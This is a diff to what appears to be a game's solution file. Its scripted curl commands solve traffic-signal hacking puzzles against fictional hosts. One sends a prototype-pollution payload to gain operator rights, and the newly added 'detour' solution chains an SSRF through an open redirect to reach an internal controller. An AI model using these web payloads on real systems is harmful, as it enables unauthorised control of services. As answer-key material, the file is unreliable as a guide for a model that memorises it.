@@ -77,6 +77,12 @@ export const solutions: Record<string, (game: Game) => void> = {
     run(g, `curl -X PATCH -d '{"__proto__":{"operator":true}}' http://hub.solonets.test/settings`);
     run(g, `curl -d '{"phase":"NS"}' http://hub.solonets.test/signals/J07`);
   },
+  detour: (g) => {
+    run(
+      g,
+      'curl "http://board.kremen.test/preview?url=http://timetable.kremen.test/go?to=http://ctrl.lan/set?node=J07%2526phase=EW"',
+    );
+  },
 };
 
 /** What to do on the road when lights are not all there is. Found by trying, kept because it works from most moments. */
